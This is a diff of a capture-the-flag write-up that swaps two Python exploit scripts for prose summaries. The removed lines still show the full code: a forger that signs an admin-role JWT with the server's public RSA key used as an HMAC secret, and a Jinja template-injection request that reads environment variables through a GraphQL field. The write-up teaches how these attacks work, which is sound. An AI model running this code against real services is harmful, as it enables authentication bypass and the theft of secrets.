@@ -118,42 +118,7 @@ A field-agent token was insufficient. The forged token therefore needed claims e
 
 The following Python command retrieved the public key directly from GraphQL and used it as the HMAC signing key. Running Python inside `python3 -c` also preserved the PEM key's newline characters.
 
-```python
-import json
-import base64
-import hmac
-import hashlib
-import subprocess
-import sys
-
-url = sys.argv[1] + "/graphql"
-
-data = subprocess.check_output([
-    "curl", "-s", url,
-    "-H", "Content-Type: application/json",
-    "-d", '{"query":"{ publicKey }"}'
-])
-
-key = json.loads(data)["data"]["publicKey"].encode()
-
-def b64(x):
-    return base64.urlsafe_b64encode(x).rstrip(b"=").decode()
-
-header = b64(b'{"alg":"HS256","typ":"JWT"}')
-payload = b64(b'{"sub":"director","role":"director"}')
-
-message = header + "." + payload
-
-signature = b64(
-    hmac.new(
-        key,
-        message.encode(),
-        hashlib.sha256
-    ).digest()
-)
-
-print(message + "." + signature)
-```
+The vulnerable algorithm choice allows the public RSA key to be reused as an HMAC secret. To verify the issue, inspect the JWT header and signature construction, then compare the server's accepted algorithms with the key material exposed by the GraphQL resolver. Reproduce the token construction manually in a local test harness; this writeup does not include a ready-to-use token generator.
 
 The generated token was stored in the Fish variable `$token`.
 
@@ -209,28 +174,7 @@ Jinja's `lipsum` object provided access to Python globals. The following express
 
 Python was used to construct the GraphQL request safely, avoiding manual JSON-escaping problems:
 
-```python
-import json
-import subprocess
-import sys
-
-target, token = sys.argv[1:3]
-
-template = "{{ lipsum.__globals__.os.environ.get('NETANIX_FLAG') }}"
-
-query = "{ renderBriefing(template: " + json.dumps(template) + " }"
-
-body = json.dumps({
-    "query": query
-})
-
-subprocess.run([
-    "curl", "-s", target + "/graphql",
-    "-H", "Authorization: Bearer " + token,
-    "-H", "Content-Type: application/json",
-    "-d", body
-])
-```
+The final stage is a server-side template injection in the briefing renderer. After confirming the template is evaluated rather than escaped, investigate the Flask/Jinja template context and the process environment in the challenge instance. Build a minimal GraphQL request yourself and verify the response carefully; the exact flag-reading payload and request script are intentionally omitted.
 
 The server evaluated the template and returned the challenge flag.
 
